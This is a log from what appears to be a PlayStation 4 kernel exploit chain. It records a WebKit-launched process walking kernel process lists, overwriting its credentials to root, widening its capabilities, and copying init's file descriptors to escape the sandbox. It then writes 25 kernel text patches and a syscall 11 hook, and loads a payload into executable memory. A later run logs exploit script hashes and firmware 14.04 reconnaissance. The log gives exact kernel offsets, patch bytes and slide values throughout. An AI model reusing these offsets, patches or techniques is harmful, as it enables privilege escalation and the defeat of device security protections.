+21:27:32	AA50-R-WIN	mapped 16 pages at physical 0x4200000..0x42fffff -> 0x200000000 (ndesc 19, kmax 0x10, VA 272/1472)
+21:27:32	AA51-R-WALK	hop 1: pid 14 at 0x4278000 ucred 0xfffff54c0422fa00 next 0xfffff54c04278b68
+21:27:32	AA52-R-WALK	hop 2: pid 13 at 0x4278b68 ucred 0xfffff54c0422fa00 next 0xfffff54c042796d0
+21:27:32	AA53-R-WALK	hop 3: pid 12 at 0x42796d0 ucred 0xfffff54c0422fa00 next 0xfffff54c0427a238
+21:27:32	AA54-R-WALK	hop 4: pid 11 at 0x427a238 ucred 0xfffff54c0422fa00 next 0xfffff54c0427ada0
+21:27:32	AA55-R-WALK	hop 5: pid 1 at 0x427ada0 ucred 0xfffff54c06194a00 next 0xfffff54c0427c000
+21:27:32	AA56-R-WALK	hop 6: pid 10 at 0x427c000 ucred 0xfffff54c0422fa00 next 0xffffffff98d7e308
+21:27:32	AA57-R-WIN	mapped 16 pages at physical 0x5200000..0x52fffff -> 0x200000000 (ndesc 19, kmax 0x14, VA 288/1472)
+21:27:32	AA58-R-BACK	back hop 1: pid 3 at 0x5274b68 ucred 0xfffff54c0422fa00 prev 0xfffff54c05274000 (VA 288/1472)
+21:27:32	AA59-R-BACK	back hop 2: pid 4 at 0x5274000 ucred 0xfffff54c0422fa00 prev 0xfffff54c0427eda0 (VA 288/1472)
+21:27:32	AA60-R-BACK	back hop 3: pid 5 at 0x427eda0 ucred 0xfffff54c0422fa00 prev 0xfffff54c0427e238 (VA 288/1472)
+21:27:32	AA61-R-BACK	back hop 4: pid 6 at 0x427e238 ucred 0xfffff54c0422fa00 prev 0xfffff54c0427d6d0 (VA 288/1472)
+21:27:32	AA62-R-BACK	back hop 5: pid 7 at 0x427d6d0 ucred 0xfffff54c0422fa00 prev 0xfffff54c0427cb68 (VA 288/1472)
+21:27:32	AA63-R-BACK	back hop 6: pid 8 at 0x427cb68 ucred 0xfffff54c0422fa00 prev 0xfffff54c05f24000 (VA 288/1472)
+21:27:32	AA64-R-WIN	mapped 16 pages at physical 0x5f00000..0x5ffffff -> 0x200000000 (ndesc 20, kmax 0x18, VA 304/1472)
+21:27:32	AA65-R-BACK	back hop 7: pid 9 at 0x5f24000 ucred 0xfffff54c0422fa00 prev 0xfffff54c05f22da0 (VA 304/1472)
+21:27:32	AA66-R-BACK	back hop 8: pid 15 at 0x5f22da0 ucred 0xfffff54c0422fa00 prev 0xfffff54c05f22238 (VA 304/1472)
+21:27:32	AA67-R-WIN	mapped 16 pages at physical 0x6000000..0x60fffff -> 0x200000000 (ndesc 19, kmax 0x18, VA 320/1472)
+21:27:32	AA68-R-BACK	back hop 16: pid 23 at 0x609a238 ucred 0xfffff54c0422fa00 prev 0xfffff54c060996d0 (VA 320/1472)
+21:27:32	AA69-R-BACK	back hop 24: pid 31 at 0x60dada0 ucred 0xfffff54c0422fa00 prev 0xfffff54c060da238 (VA 320/1472)
+21:27:32	AA70-R-WIN	mapped 16 pages at physical 0x7000000..0x70fffff -> 0x200000000 (ndesc 19, kmax 0x1c, VA 336/1472)
+21:27:33	AA71-R-WIN	mapped 16 pages at physical 0x7100000..0x71fffff -> 0x200000000 (ndesc 19, kmax 0x1c, VA 352/1472)
+21:27:33	AA72-R-WIN	mapped 16 pages at physical 0x6300000..0x63fffff -> 0x200000000 (ndesc 20, kmax 0x19, VA 368/1472)
+21:27:33	AA73-R-BACK	back hop 32: pid 40 at 0x70d4b68 ucred 0xfffff54c07360c00 prev 0xfffff54c07402da0 (VA 368/1472)
+21:27:33	AA74-R-WIN	mapped 16 pages at physical 0x7400000..0x74fffff -> 0x200000000 (ndesc 19, kmax 0x1d, VA 384/1472)
+21:27:33	AA75-R-WIN	mapped 16 pages at physical 0x7800000..0x78fffff -> 0x200000000 (ndesc 19, kmax 0x1e, VA 400/1472)
+21:27:33	AA76-R-BACK	back hop 40: pid 48 at 0x71f8b68 ucred 0xfffff54c50202e00 prev 0xfffff54c078a4b68 (VA 400/1472)
+21:27:33	AA77-R-WIN	mapped 16 pages at physical 0x50500000..0x505fffff -> 0x200000000 (ndesc 19, kmax 0x141, VA 416/1472)
+21:27:33	AA78-R-BACK	back hop 48: pid 56 at 0x63fe238 ucred 0xfffff54c50499e00 prev 0xfffff54c0789e238 (VA 416/1472)
+21:27:33	AA79-R-WIN	mapped 16 pages at physical 0x7300000..0x73fffff -> 0x200000000 (ndesc 20, kmax 0x1d, VA 432/1472)
+21:27:33	AA80-R-BACK	back hop 55: pid 69 at 0x73fe238 ucred 0xfffff54c50714200 prev 0xffffffff98d7c538 (VA 432/1472)
+21:27:33	AA81-R-HEAD	list head is pid 69 at 0x73fe238; its le_prev is 0xffffffff98d7c538 => &allproc
+21:27:33	AA82-R-BACK-PIDS	backward pid chain from the seed toward the head: 3 4 5 6 7 8 9 15 16 17 18 19 20 21 22 23 24 25 26 27 28 29 30 31 32 33 34 35 36 38 39 40 41 42 43 44 45 46 47 48 49 50 51 52 53 54 55 56 57 58 59 60 67 68 69
+21:27:33	AA83-R-BACK-DONE	56 backward hops; &allproc = 0xffffffff98d7c538; reached &allproc at 0xffffffff98d7c538 after 56 hops
+21:27:33	AA84-R-UCRED-SHARE	our ucred 0xfffff54c50714200 is shared with 0 other known proc(s)
+21:27:33	AA85-R-WALK-DONE	7 hops, 11 16-page windows, 62 procs known, ours FOUND pid 69 at 0x73fe238; halted: reached the end of allproc after 7 hops
+21:27:33	AA86-R-GLOBALS	slide 0x15054000 => proc0 0xffffffff98d7e308 vmspace0 0xffffffff98d7ee70 prison0 0xffffffff98cb0110 (all four are xrefd together by proc0_init sub_FFFFFFFF822485D0 at those exact link addresses)
+21:27:33	AA87-R-SLIDE	&allproc runtime 0xffffffff98d7c538 link 0xffffffff83d28538 => SLIDE 0x15054000, text base 0xffffffff97254000, 2 MiB aligned false
+21:27:33	AA88-R-UCRED-MAP	our ucred physical 0x50714200 -> page 0x50710000 + 0x4200; mapped at 0x200000000
+21:27:33	AA89-R-UCRED	cr_ref 0x76 uid 0x1 ruid 0x1 svuid 0x1 ngroups 0x1 rgid 0x1 svgid 0x1 authid 0x38000000:0x10000011 +0x60 0x0
+21:27:33	AA90-R-GATES	authid true uid111 true ids111 true ptrs true zero true pid true ref true solo true => WRITE true  [cred+0x60 0x0 +0x64 0x20000380 +0x68 0xff00 +0x6c 0x80000000]
+21:27:33	AA91-R-PROC-HEAD	our proc 0x73fe238 p_ucred 0xfffff54c50714200 p_fd 0xfffff54c50546a00 p_vmspace 0xfffff54c0627b650
+21:27:33	AA92-R-ROOT	uid before 1 -> ucred now uid 0x0 ruid 0x0 svuid 0x0 -- getuid() returns 0  ROOT=true
+21:27:33	AA93-DX-CACHE	streamed 8 MiB of our own WB memory to evict L1/L2, then getuid() returns 0 (was 0); our mapping now reads uid 0x0 ruid 0x0  FLIPPED=true
+21:27:33	AA94-DX-REWRITE	wrote the five dwords again after the eviction: our mapping reads uid 0x0 ruid 0x0 svuid 0x0 -- getuid() returns 0  ROOT=true
+21:27:33	AA95-DX-SECOND	second mapping of physical 0x50710000 at 0x200000000: uid 0x0 ruid 0x0 svuid 0x0 cr_ref 0x76 authid 0x38000000:0x10000011  => the write REACHED DRAM (H2: the kernel reads another cred)
+21:27:33	AA96-DX-CONTROL	cred+0x40 on physical 0x50714200: wrote 0x5eed1234 via 0x200000000 -> same VA reads 0x5eed1234, the SECOND mapping 0x200000000 reads 0x5eed1234  COHERENT=true ; restored to 0x0/0x0
+21:27:33	AA97-DX-THREAD	thread 1 at 0x50924590 td_proc 0xfffff54c073fe238 our p_ucred appears at offset(s) [0x130] ; DMAP qwords: 0x8=0x73fe238 0x10=0x72ec000 0x18=0x73fe248 0x38=0x7613500 0x50=0x779ac80 0x58=0x4226380 0x60=0x60dcd38 0x78=0x50920840 0x80=0x5073d680 0xb8=0x50924640 0xc0=0x73fe238 0xe8=0x5073d680 0x130=0x50714200
+21:27:33	AA98-DX-THREAD	thread 2 at 0x72ec000 td_proc 0xfffff54c073fe238 our p_ucred appears at offset(s) [0x130] ; DMAP qwords: 0x8=0x73fe238 0x10=0x78cf7a0 0x18=0x509245a0 0x38=0x7613300 0x50=0x779b210 0x58=0x4226378 0x60=0x60dcd38 0x78=0x421e040 0x80=0x6038980 0xb8=0x72ec0b0 0xc0=0x73fe238 0xe8=0x6038980 0x130=0x50714200
+21:27:33	AA99-DX-THREAD	thread 3 at 0x78cf7a0 td_proc 0xfffff54c073fe238 our p_ucred appears at offset(s) [0x130] ; DMAP qwords: 0x8=0x73fe238 0x10=0x507137a0 0x18=0x72ec010 0x38=0x78c4a80 0x50=0x7836c80 0x58=0x4226350 0x60=0x60dcd38 0x68=0x7e0f080 0x78=0x7617240 0x80=0x6322c00 0xb8=0x78cf850 0xc0=0x73fe238 0xe8=0x7e0f0c0 0x130=0x50714200
+21:27:34	AA100-DX-THREAD	thread 4 at 0x507137a0 td_proc 0xfffff54c073fe238 our p_ucred appears at offset(s) [0x130] ; DMAP qwords: 0x8=0x73fe238 0x10=0x50914b20 0x18=0x78cf7b0 0x38=0x50709380 0x50=0x71a26f0 0x58=0x4226348 0x60=0x60dcd38 0x78=0x7d34840 0x80=0x50636a80 0xb8=0x50713850 0xc0=0x73fe238 0xe8=0x50636a80 0x130=0x50714200
+21:27:34	AA101-DX-THREAD	thread 5 at 0x50914b20 td_proc 0xfffff54c073fe238 our p_ucred appears at offset(s) [0x130] ; DMAP qwords: 0x8=0x73fe238 0x10=0x509150b0 0x18=0x507137b0 0x38=0x78c4900 0x58=0x4226320 0x60=0x60dcd38 0x68=0x7e0e780 0x78=0x7617000 0x80=0x50634f00 0xb8=0x50914bd0 0xc0=0x73fe238 0xe8=0x7e0e7c0 0x130=0x50714200
+21:27:34	AA102-DX-THREAD	thread 6 at 0x509150b0 td_proc 0xfffff54c073fe238 our p_ucred appears at offset(s) [0x130] ; DMAP qwords: 0x8=0x73fe238 0x10=0x7f8b210 0x18=0x50914b30 0x20=0x72e6160 0x38=0x78c4880 0x50=0x78ee160 0x58=0x4226318 0x60=0x60dcd38 0x78=0x7616f40 0x80=0x5073cc80 0xb8=0x50915160 0xc0=0x73fe238 0xe8=0x5073cc80 0x130=0x50714200
+21:27:34	AA103-DX-THREAD	thread 7 at 0x7f8b210 td_proc 0xfffff54c073fe238 our p_ucred appears at offset(s) [0x130] ; DMAP qwords: 0x8=0x73fe238 0x10=0x7f8c000 0x18=0x509150c0 0x38=0x704d000 0x50=0x78ee6f0 0x58=0x4226310 0x60=0x60dcd38 0x78=0x783e880 0x80=0x7d8b880 0xb8=0x7f8b2c0 0xc0=0x73fe238 0xe8=0x7d8b880 0x130=0x50714200
+21:27:34	AA104-DX-THREAD	thread 8 at 0x7f8c000 td_proc 0xfffff54c073fe238 our p_ucred appears at offset(s) [0x130] ; DMAP qwords: 0x8=0x73fe238 0x10=0x50916160 0x18=0x7f8b220 0x20=0x509166f0 0x38=0x704cf00 0x50=0x78eec80 0x58=0x4226308 0x60=0x60dcd38 0x68=0x79b7080 0x78=0x783e700 0x80=0x6118200 0xb8=0x7f8c0b0 0xc0=0x73fe238 0xe8=0x6118200 0x130=0x50714200
+21:27:34	AA105-DX-THREAD	thread 9 at 0x50916160 td_proc 0xfffff54c073fe238 our p_ucred appears at offset(s) [0x130] ; DMAP qwords: 0x8=0x73fe238 0x10=0x7197210 0x18=0x7f8c010 0x38=0x78c4700 0x50=0x779c000 0x58=0x42262e0 0x60=0x60dcd38 0x78=0x7616d00 0x80=0x7e0e880 0xb8=0x50916210 0xc0=0x73fe238 0xe8=0x7e0e880 0x130=0x50714200
+21:27:34	AA106-DX-THREAD	thread 10 at 0x7197210 td_proc 0xfffff54c073fe238 our p_ucred appears at offset(s) [0x130] ; DMAP qwords: 0x8=0x73fe238 0x10=0x509166f0 0x18=0x50916170 0x38=0x7198580 0x50=0x779c590 0x58=0x42262d8 0x60=0x60dcd38 0x78=0x719cd80 0x80=0x611f580 0xb8=0x71972c0 0xc0=0x73fe238 0x130=0x50714200
+21:27:34	AA107-DX-THREAD	thread 11 at 0x509166f0 td_proc 0xfffff54c073fe238 our p_ucred appears at offset(s) [0x130] ; DMAP qwords: 0x8=0x73fe238 0x18=0x7197220 0x38=0x425c200 0x50=0x78f0000 0x58=0x42262d0 0x60=0x60dcd38 0x78=0x7616c40 0x80=0x5066c880 0xb8=0x509167a0 0xc0=0x73fe238 0xe8=0x5066c880 0x130=0x50714200
+21:27:34	AA108-DX-THREADS-DONE	11 thread(s) of our proc inspected
+21:27:34	AA109-DX-FINAL	getuid() at the end of the fire: 0  ROOT=true
+21:27:34	AA110-ES1-FILEDESC	init p_fd 0xfffff54c0422dc00 ours 0xfffff54c50546a00
+21:27:34	AA111-ES1-SLOTS	filedesc slot compare: 0x0 init 0xfffff54c0422dc98 ours 0xfffff54c50310400 | 0x8 init 0xfffff54c0422dd38 ours 0xfffff54c50310600 | 0x10 init 0xfffff54c061fd128 ours 0xfffff54c509ee068 | 0x18 init 0xfffff54c061fd128 ours 0xfffff54c509ee068 | 0x20 init 0x000000000 ours 0xfffff54c509ee068 | 0x28 init 0x000000014 ours 0x000000040 | 0x30 init 0xfffff54c0422dd50 ours 0xfffff54c50546b50 | 0x38 init 0x400000005 ours 0x3900000038 | 0x40=same
+21:27:34	AA112-ES2-PATHS-BEFORE	/ OK[.,..,dev,system_tmp,cp1RKxOer0,av_contents,user,rnps]  /dev OK[dipsw,random,urandom,dmem0,dce,rng]  /system e2  /system_ex e2  /mnt e2  /mnt/sandbox e2  /mnt/usb0 e2  /user OK[.,..,system,home]  /data e2  /preinst e2  /update e2  /host e2  /app0 e2  /system/common/lib e2  /system/priv/lib e2
+21:27:34	AA113-ES3-ESCAPE	copied init's slots 0x10:0xfffff54c509ee068->0xfffff54c061fd128 0x18:0xfffff54c509ee068->0xfffff54c061fd128 ; now 0x10=0xfffff54c061fd128 0x18=0xfffff54c061fd128 0x20=0xfffff54c509ee068
+21:27:34	AA114-ES4-PATHS-AFTER-FD	/ OK[.,..,adm,app_tmp,data,dev,eap_user,eap_vsh,hdd,host,hostapp,mini-syscore.elf,mnt,preinst,preinst2,safemode.elf,SceSysAvControl.elf,system,system_data,system_ex,system_tmp,update,usb,user]  /dev OK[.,..,geom.ctl,devctl,dipsw,console,deci_stdout,deci_stderr,deci_tty2,deci_tty3,deci_tty4,deci_tty5,deci_tty6,deci_tty7,deci_ttya0,deci_ttyb0,deci_ttyc0,deci_coredump,deci_stdin,sdk_eventlog,fd,stdin,stdout,stderr]  /system OK[.,..,common,priv,sys,vsh]  /system_ex OK[.,..,app,common_ex,etc,mbus,rnps,vsh_asset]  /mnt OK[.,..,sandbox,pfs,disc,ext0,rnps,usb0,usb1,usb2,usb3,usb4,usb5,usb6,usb7]  /mnt/sandbox OK[.,..,NPXS20001_000,NPXS21003_000,NPXS21000_000,NPXS21002_000,NPXS21004_000,NPXS21006_000,NPXS21010_000,NPXS21016_000,NPXS21019_000,NPXS21007_000,NPXS21020_000]  /mnt/usb0 OK[.,..]  /user OK[.,..,settings,data,app,temp,priv,common,av_contents,music_player_service,appmeta,bgft,home,system,savedata,sshared,license,patch,download,trophy,hdmeta.dat]  /data OK[.,..,sce_logs,GoldHEN,cache0001,pkg,sce_coredumps,profile.dat,onefamily,payloads,OrbiSkate,memory.log,self,Loader_Logs.txt,itemzflow_daemon,itemzflow,tmp_eb167729.json,ScoobyOP,tmp_eb167729.png,scooby-manager,tmp_eaeb96f8.json,JoUI,hen,JobeesLair-service]  /preinst OK[.,..,common,priv]  /update OK[.,..,PS4UPDATE.PUP,updateinfo.bin,orbis_swu.self,PS4UPDATE.PUP.net.temp]  /host OK[.,..]  /app0 e2  /system/common/lib OK[.,..,remote-web-inspector,theme,I18N.CJK.dll.sprx,I18N.MidEast.dll.sprx,I18N.Other.dll.sprx,I18N.Rare.dll.sprx,I18N.West.dll.sprx,I18N.dll.sprx,JSC.Net.dll.sprx,LoginMgrUIProcess.self,LoginMgrWebProcess.self,Microsoft.CSharp.dll.sprx,Mono.CSharp.dll.sprx,Mono.Data.Sqlite.dll.sprx,Mono.Data.Tds.dll.sprx,Mono.Security.dll.sprx,NKNetworkProcess.self,NKNetworkProcessWebApp.self,NKUIProcess.self,NKWebProcess.self,NKWebProcessHeapLimited.self,Newtonsoft.Json.PlayStation.dll.sprx]  /system/priv/lib OK[.,..,libSceAc3Enc.sprx,libSceAudiodReport.sprx,libSceAudiodecCpuDts.sprx,libSceAudiodecCpuDtsHdMa.sprx,libSceAudiodecCpuLpcm.sprx,libSceComposite.sprx,libSceDipsw.sprx,libSceDiscMapForVsh.sprx,libSceDseehx.sprx,libSceDtsEnc.sprx,libSceFsInternalForVsh.sprx,libSceGnmDriver_sys.sprx,libSceLoginMgrServer.sprx,libSceMarlin.sprx,libSceNpRemotePlaySessionSignaling.sprx,libSceS3da.sprx,libSceSdma.sprx,libSceSulphaDrv.sprx,libSceVencCore.sprx,libSceVencCoreForNeo.sprx,libSceVisionManager.sprx,libSceVorbisDec.sprx]
+21:27:34	AA115-ES5-CRED-WIDE	cred 0x40..0xfc (64 dwords): 0x0 0x0 0x0 0x0 0x0 0x0 0x10000011 0x38000000 0x0 0x20000380 0xff00 0x80000000 0x0 0x0 0x0 0x0 0x80000000 0x40004000 0x0 0x0 0x5 0x8000000 0xffff4000 0xf0000000 0x7e08c3a 0xad47e3b8 0xe3a275af 0x659d16e3 0x0 0x0 0x0 0x0 0x0 0x0 0x0 0x0 0x0 0x0 0x0 0x0 0x0 0x0 0xffffffff 0x0 0x0 0x0 0x4 0x0
+21:27:34	AA116-ES5-CAPS	authid 0x48010000:0x13 caps0 0xffffffff:0xffffffff caps1 0xffffffff:0xffffffff  WROTE=true
+21:27:34	AA117-ES6-CONTROL	uid 0 ; setpriority(-20) ret 0 errno 2 ; getpriority 0  => capabilities OPENED THE PRIVILEGE (was EACCES at uid 0 alone)
+21:27:34	AA118-ES6-PATHS-AFTER-CAPS	/ OK[.,..,adm,app_tmp,data,dev,eap_user,eap_vsh,hdd,host,hostapp,mini-syscore.elf,mnt,preinst,preinst2,safemode.elf,SceSysAvControl.elf,system,system_data,system_ex,system_tmp,update,usb,user]  /dev OK[.,..,geom.ctl,devctl,dipsw,console,deci_stdout,deci_stderr,deci_tty2,deci_tty3,deci_tty4,deci_tty5,deci_tty6,deci_tty7,deci_ttya0,deci_ttyb0,deci_ttyc0,deci_coredump,deci_stdin,sdk_eventlog,fd,stdin,stdout,stderr]  /system OK[.,..,common,priv,sys,vsh]  /system_ex OK[.,..,app,common_ex,etc,mbus,rnps,vsh_asset]  /mnt OK[.,..,sandbox,pfs,disc,ext0,rnps,usb0,usb1,usb2,usb3,usb4,usb5,usb6,usb7]  /mnt/sandbox OK[.,..,NPXS20001_000,NPXS21003_000,NPXS21000_000,NPXS21002_000,NPXS21004_000,NPXS21006_000,NPXS21010_000,NPXS21016_000,NPXS21019_000,NPXS21007_000,NPXS21020_000]  /mnt/usb0 OK[.,..]  /user OK[.,..,settings,data,app,temp,priv,common,av_contents,music_player_service,appmeta,bgft,home,system,savedata,sshared,license,patch,download,trophy,hdmeta.dat]  /data OK[.,..,sce_logs,GoldHEN,cache0001,pkg,sce_coredumps,profile.dat,onefamily,payloads,OrbiSkate,memory.log,self,Loader_Logs.txt,itemzflow_daemon,itemzflow,tmp_eb167729.json,ScoobyOP,tmp_eb167729.png,scooby-manager,tmp_eaeb96f8.json,JoUI,hen,JobeesLair-service]  /preinst OK[.,..,common,priv]  /update OK[.,..,PS4UPDATE.PUP,updateinfo.bin,orbis_swu.self,PS4UPDATE.PUP.net.temp]  /host OK[.,..]  /app0 e2  /system/common/lib OK[.,..,remote-web-inspector,theme,I18N.CJK.dll.sprx,I18N.MidEast.dll.sprx,I18N.Other.dll.sprx,I18N.Rare.dll.sprx,I18N.West.dll.sprx,I18N.dll.sprx,JSC.Net.dll.sprx,LoginMgrUIProcess.self,LoginMgrWebProcess.self,Microsoft.CSharp.dll.sprx,Mono.CSharp.dll.sprx,Mono.Data.Sqlite.dll.sprx,Mono.Data.Tds.dll.sprx,Mono.Security.dll.sprx,NKNetworkProcess.self,NKNetworkProcessWebApp.self,NKUIProcess.self,NKWebProcess.self,NKWebProcessHeapLimited.self,Newtonsoft.Json.PlayStation.dll.sprx]  /system/priv/lib OK[.,..,libSceAc3Enc.sprx,libSceAudiodReport.sprx,libSceAudiodecCpuDts.sprx,libSceAudiodecCpuDtsHdMa.sprx,libSceAudiodecCpuLpcm.sprx,libSceComposite.sprx,libSceDipsw.sprx,libSceDiscMapForVsh.sprx,libSceDseehx.sprx,libSceDtsEnc.sprx,libSceFsInternalForVsh.sprx,libSceGnmDriver_sys.sprx,libSceLoginMgrServer.sprx,libSceMarlin.sprx,libSceNpRemotePlaySessionSignaling.sprx,libSceS3da.sprx,libSceSdma.sprx,libSceSulphaDrv.sprx,libSceVencCore.sprx,libSceVencCoreForNeo.sprx,libSceVisionManager.sprx,libSceVorbisDec.sprx]
+21:27:34	AA119-DX-VERDICT	SHARED=true CONTROL_COHERENT=true threads=11
+21:27:34	AA120-KX0-HUNT	187 pages probed on a 2 MiB grid in 26 ms ; VA 639/1472 ; page 0x17400000 carries the 32-byte signature of rva 0x1ac000 => KPB 0x17254000
+21:27:34	AA121-KX1-KPB	kernel physical base 0x17254000 ; rva -> phys is a direct add ; 31 target rows ; highest rva 0x1102dac
+21:27:34	AA122-KX5-BATCH	one reaim for 11 pages: 0x17250000 0x173c0000 0x17400000 0x17440000 0x17510000 0x17550000 0x175e0000 0x17610000 0x17670000 0x17870000 0x18350000
+21:27:34	AA123-KX6-BATCH-OK	11 pages at 0x200000000 with 19 descriptors, kmax 0x60
+21:27:34	AA124-KX7-STOCK	30 site(s) hold their STOCK bytes, 0 differ, 1 not checkable
+21:27:34	AA125-KX8-ROWS	0x490@0x17254490=ffffffff 0x4b5@0x172544b5=7213 0x4b9@0x172544b9=750f 0x4c2@0x172544c2=7269 0xacd@0x17254acd=7617 0x1b7694@0x1740b694=0f84c0000000 0x1b7bd3@0x1740bbd3=0f850b020000 0x1b7be3@0x1740bbe3=0f84fb010000 0x1b7c03@0x1740bc03=0f8481010000 0x1b7c48@0x1740bc48=0f8239010000 0x1fae4a@0x1744ee4a=33 0x1fae4d@0x1744ee4d=33 0x2bda0d@0x17511a0d=7617 0x2bda51@0x17511a51=761b 0x2bdacd@0x17511acd=7617 0x2bdb11@0x17511b11=761b 0x2bdcbd@0x17511cbd=7617 0x2be16d@0x1751216d=7617 0x2be23d@0x1751223d=7617 0x2fce2c@0x17550e2c=0f85ad070000 0x3922a6@0x175e62a6=742a 0x3be700@0x17612700=554889e5 0x628ac4@0x1787cac4=7407 0x6293af@0x1787d3af=7541 0x427df0@0x1767bdf0=0f8e2d010000 0x1102d80@0x18356d80=00000000 0x1102d88=computed-at-write-time 0x1102dac@0x18356dac=04000000 0x1c0@0x172541c0=0f01f86548892425 0x1c8@0x172541c8=a8020000 0x170a56@0x173c4a56=ff26
+21:27:34	AA126-KX9-VERDICT	ALL 30 checkable sites are stock. The kernel is UNPATCHED and every address was walked for THIS boot.
+21:27:34	AA127-KXW0-SYSENT	sysent[11].sy_call stock 0xffffffff97414710 is NOSYS => kernel VA base 0xffffffff97254000 (slide 0x15054000)
+21:27:34	AA128-KXW1-TEXT	25 text patch(es) read back exactly, 0 did not
+21:27:34	AA129-KXW2-SYSENT	sy_call 0xffffffff973c4a56 ok=true | sy_narg 0x0->0x2 ok=true | sy_thrcnt 0x4->0x1 ok=true
+21:27:35	AA130-KXW3-EVICT	streamed 8 MiB of our own WB memory after the writes (sum 0)
+21:27:35	AA131-KXW4-REREAD	after the eviction: 27 patched value(s) still correct, 0 not; sy_call 0xffffffff973c4a56 ok=true
+21:27:35	AA132-KXW5-VERDICT	KERNEL PATCHED: 25 text sites + sysent[11] (sy_call = kbase+0x170a56 = 0xffffffff973c4a56, narg 2, thrcnt 1). syscall 11 is armed and was NOT called from here.
+21:27:35	AA133-SR-TEXT	82627df0 now reads 90e92d010000 and it verified after the eviction. The blockpool destructor's DMEM release walk is unreachable for EVERY pool in the system, so no process exit can panic. The jump target is unchanged (82627F23), so the unlink, the dword_FFFFFFFF844CD270[idx] decrement, the mtx_unlock and the free(pool) all still run. Cost: DMEM blocks leak until reboot.
+21:27:35	AA134-SR-SKIP	post-kexec: already safe by jle -> jmp at .text rva 0x427df0 -- the destructor cannot reach the release walk, so there is nothing left to neutralise object by object
+21:27:35	AA135-R-SUMMARY	procs 62 | bfs 11 | VA 650/1472 blocks | slide 0x15054000 | ROOT true
+21:27:35	AA136-KEEP	A 0x1,0x0,0x2,0x1 V 0x36b,0x0,0xfffffdd4,0x1 W 0x0,0x0,0x28a,0x1
+21:27:35	AA137-TEARDOWN	draining and closing 3 pools, keeping 3
+21:27:35	AA138-NB-CLOSE	closing 44 neighbourhood pools, reverse
+21:27:35	AA139-NB-DONE	44 of 44 closed, skipped none
+21:27:35	AA140-SR-SKIP	post-teardown: already safe by jle -> jmp at .text rva 0x427df0 -- the destructor cannot reach the release walk, so there is nothing left to neutralise object by object
+21:27:35	AA141-END	fire BH complete, GATE=pass TRIPLE=false SAFE-RELEASE=SAFE-TO-DIE (exit is SAFE)
+21:27:37	H4-LOAD	len 574464 head e98b590000f3 entry 0x5990 chunks 9 sum 0x19df1a9 gates 16/16  ALL PASS
+21:27:43	H4-MAP	anon-rwx RWX 20f400000 size 0x200000 prefaulted 512 pages, copied 574464/574464 spot-check bad 0
+21:27:56	H4-CHECK	compared 574464 bytes: mismatch 0, BSS non-zero 0, head e98b590000f3 => READY=true
+21:27:56	H4-GO	pthread_create @8219294d0 prologue 0x55 rc 0 handle 880b5cba0 entry 0x5990 STARTED=true
+
+=== run 2026-12-16T21:42:52 ===
+ARTIFACT-SHA256	h.html	b7bce409f2098482eb108faa7cbdcd74c66f3b0452696f3c20d2c9a2496b1b25
+ARTIFACT-SHA256	chain_afunix.js	6382c9490bea8a58881db576d644577dac106ccf8b7f19ad2ab9973a0aa38aff
+ARTIFACT-SHA256	core.js	3acf7e09988f10f800ca22bac1d4965b89ebb5ce2da4850089918fd1a457df4e
+ARTIFACT-SHA256	mem.js	4a1b688e8061372bc8400e911c8e191b7e19e4b6286dcdeb3eef4971c5168a22
+ARTIFACT-SHA256	int64.js	a79a3334a3f2c75b9a238ab1093796e326251c97ac5d02663eae5b14bf80f652
+ARTIFACT-SHA256	ps4_offsets.js	416100c1ea785758e5a2fbae728307a194c63c53f4f9d891751a2a72eeeda9d2
+ARTIFACT-SHA256	fw14_patch_kexec_1404.js	00544a41a9aa178b50a3aedc2debd01a95d9115b2d5ae97566c66752ed712f5c
+ARTIFACT-SHA256	patches/1404patch.bin	d6ca7c6f6f7a68a4b8e3c2e58127bc1ee25de71fb12f5ff72445c73fc7eedd3c
+ARTIFACT-SHA256	stages/01_fire_bh.js	5c4dd0da8bebb05a4521a6fd739bdfe3a7ae53e4e4c8d9012e39b0474c2cc2e4
+ARTIFACT-SHA256	stages/02_hen_def.js	81df8cf3d985137350435258e16cec9edb405825dc97f05f1a1b8a9d8b6eefe8
+ARTIFACT-SHA256	payload.bin	0fc404c5ab432fc5260c738617875e86af4d4d92f60071185484504fe0eee9aa
+21:46:38	H1-SAFE-MODE	WebProcess userland evidence only; patch/payload fetch disabled
+21:46:38	KPATCH-BLOB	NOT LOADED (patches/1404.bin) -- stage 9 will not run
+21:46:38	FW	14.04
+21:46:38	PAYLOAD-BLOB	NOT LOADED -- stage 10 will not run
+21:46:38	FW-STATUS	14.04 -- state=DEVICE-CONFIRMED-2026-12-03 shares=14.00 device=pid=66-uid=1-webkit@80de40000-libkernel@821658000-model=DG1101SKF84HV-read-canary-0x1352a11e-write-canary-0x534f4e59-restored-15/15-gadgets-gated-35/35-stubs-seeded-0-rejected-stub-scan-50/50-307ms-syscall-race-46/46-chain-own-scan-296-stubs-max-677-main-thread-pivot-lands-20104c1c0-EXACT-pass=6-fail=0 device-kern.version=r231040/release_branches/release_14.040-Nov-26-2026-05:25:38 == OUR-IMAGE-EXACTLY-first-time-in-this-project-the-device-build-matches-the-kernel-ELF-in-hand KBASE-LEAK-MEASURED-DEAD=routeLeakProof-x2-and-routeAioImageAnchor(3)-all-rc=0-4104B-13msgs-parseComplete-groom-freed=true-routeWasNextSyscall=true-yet-heap=0-image=0-bases=0 => rt_msg2-bzero(w_tmem)-CONFIRMED-ON-HARDWARE sysctl-allowlist-IDENTICAL-to-14.02-10-open-5-refused image=REAL-14.04-PUP-sha256-f3516f61-kernel-b715b501-webkit=BYTE-IDENTICAL-to-13.50/14.00/14.02-sha256-48fa2ace-70255992B-hashed-from-disk libkernel=J02702003-hash-DIFFERS-but-84-bytes-total-60-are-build-id-digits-in-log-strings-1-is-a-masked-version-immediate-at-rva-33c10-0-mismatches-at-any-used-RVA-35/35-stubs-byte-identical kernel=1404-IMAGE-IN-HAND-BUT-NO-BLOB-kpatch-DISABLED note=BOTH-ENDS-OF-THE-14.02-CHAIN-ARE-CLOSED-ON-14.04-sdma-f_attach-gained-a-kn_fp-check-and-rt_msg2-gained-bzero(w_tmem)-so-the-kbase-leak-is-patched=>USERLAND-AND-RECON-ONLY-this-row-exists-to-READ-the-patches-live-not-to-exploit-them
+21:46:38	FW-ALIAS	14.04 uses the 14.00 offset table (alias_of); all firmware gates compare against 14.00
+21:46:38	DRY-RUN-PLAN	budget=400 spray=512  -- ARMED: the worker issues a REAL aio_multi_delete
+21:46:38	ATTEMPT-START	[1] attempt-persisted=true-capture-ms=50-compose-ms=100
+21:46:38	SSV-BUILD	[1] k=2-n=512
